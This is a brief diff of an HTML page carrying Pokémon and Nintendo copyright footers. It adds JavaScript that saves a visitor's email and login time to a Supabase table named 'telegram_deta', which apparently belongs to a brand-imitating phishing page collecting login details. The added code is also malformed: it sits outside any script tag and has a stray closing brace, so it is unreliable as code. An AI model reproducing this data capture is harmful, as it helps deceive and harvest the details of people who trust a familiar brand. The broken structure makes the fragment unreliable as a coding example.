@@ -218,6 +218,16 @@
         &copy; 2026 Pokémon.<br>
         &copy; 1995 - 2026 Nintendo/Creatures Inc./GAME FREAK inc. TM, &reg; Nintendo.
     </div>
+  const { data, error } = await supabase
+    .from('telegram_deta')
+    .insert([{ email: email, login_time: new Date().toISOString() }]);
 
+  if (error) {
+    console.error('Error inserting data:', error);
+  } else {
+    console.log('Data saved:', data);
+  }
+}
+    
 </body>
 </html>
